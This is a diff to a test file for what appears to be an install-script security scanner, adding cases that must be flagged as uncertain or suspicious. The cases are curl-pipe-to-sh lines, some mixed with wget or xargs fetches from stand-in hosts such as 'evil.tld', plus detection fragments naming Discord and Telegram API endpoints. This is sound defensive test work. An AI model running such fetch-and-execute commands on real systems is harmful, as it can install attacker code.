@@ -59,7 +59,10 @@ def test_unknown_pipe_shell_in_install_script_is_strong():
     "sudo apt-get update && sudo apt-get install -y --no-install-recommends git curl; curl -fsSL https://get.docker.com | sh",
     "apt install curl -y && curl https://get.docker.com | sh", "apt install -y curl wget && curl https://get.docker.com | sh",
     "apk add --no-cache curl bash && curl https://get.docker.com | sh", "which curl && curl https://get.docker.com | sh",
-    "curl --retry 3 --connect-timeout 10 --max-time 120 -fsSL https://get.docker.com | sh"])
+    "curl --retry 3 --connect-timeout 10 --max-time 120 -fsSL https://get.docker.com | sh",
+    "RUN apt-get update && apt-get install -y curl && curl -fsSL https://get.docker.com | sh",
+    "RUN sudo apt install -y curl || apk add curl; curl https://get.docker.com | sh", "  sudo yum install -y wget; curl https://get.docker.com | sh",
+    "true | apt install -y curl && curl https://get.docker.com | sh", "ls | xargs rm; which curl || curl https://get.docker.com | sh"])
 def test_known_installers(line):
     assert verdict(files={"install.sh": line}) == p.BELIRSIZ
     assert not any("shell" in r for r in p.analyze(META, OWN, [], {"install.sh": line}, "CVE-2026-1000", NOW)[2])
@@ -93,7 +96,12 @@ def test_known_installers(line):
     "apt install -y curl & wget evil && curl https://get.docker.com | sh",
     "curl --retry https://get.docker.com 3 | sh", "curl --retry evil https://get.docker.com | sh",
     "curl --retry 3232235777 https://get.docker.com | sh", "curl --proxy 127 https://get.docker.com | sh",
-    "curl --insecure https://get.docker.com | sh", "curl -k https://get.docker.com | sh"])
+    "curl --insecure https://get.docker.com | sh", "curl -k https://get.docker.com | sh",
+    'sh -c "$(curl apt install 3232235777;)"; curl https://get.docker.com | sh', "wget apt install evil; curl https://get.docker.com | sh",
+    "curl sudo apt install evil && curl https://get.docker.com | sh", "curl RUN apt add evil && curl https://get.docker.com | sh",
+    "echo evil.tld | xargs wget && curl https://get.docker.com | sh", "echo evil.tld | xargs -n 1 -P4 sudo curl; curl https://get.docker.com | sh",
+    "echo evil.tld | xargs -d ';' wget && curl https://get.docker.com | sh", "echo evil.tld | xargs xargs wget || curl https://get.docker.com | sh",
+    "echo evil.tld | gxargs wget&& curl https://get.docker.com | sh", "echo evil.tld | xargs curl https://get.docker.com | sh"])
 def test_unknown_or_mixed_addresses(line):
     assert verdict(files={"install.sh": line}) == p.SUPHELI
 
@@ -116,6 +124,11 @@ SHAPES = {
     "curl-newline": "curl\n", "curl-spaces": "curl  ", "curl-spaces-known": (KNOWN + " ; curl", " "), "curl-and": (KNOWN + " ", "curl && "),
     "apt": (KNOWN + " ", "apt "), "apt-install": (KNOWN + " ", "apt install "), "apt-packages": (KNOWN + " apt install", " a"),
     "apt-options": (KNOWN + " apt", " -y"), "apt-spaces": (KNOWN + " apt install", " "), "apt-word": (KNOWN + " apt install ", "a"),
+    "separators": (KNOWN + " ", ";"), "separator-spaces": (KNOWN + " ;", " "), "separator-sudo": (KNOWN + " ", "; sudo "),
+    "separator-run-spaces": (KNOWN + " ", "; RUN" + " " * 500), "separator-apt": (KNOWN + " ", "&& sudo apt install a "),
+    "sudo-spaces": (KNOWN + " ; sudo", " "), "xargs": (KNOWN + " ", "xargs "), "xargs-spaces": (KNOWN + " xargs", " "),
+    "xargs-word": (KNOWN + " xargs ", "a"), "xargs-args": (KNOWN + " ", "xargs -n 1 a "), "xargs-quotes": (KNOWN + " xargs ", "';"),
+    "xargs-cur": (KNOWN + " xargs ", "cur "), "xargs-joined": (KNOWN + " ", "xargs"),
     "retry": "curl --retry 3 | sh ", "retry-spaces": "curl --retry" + " " * 180 + "|sh ", "discord": "discordapp.com/api/", "telegram": "api.telegram.org/", "digit": "1"}
 
 
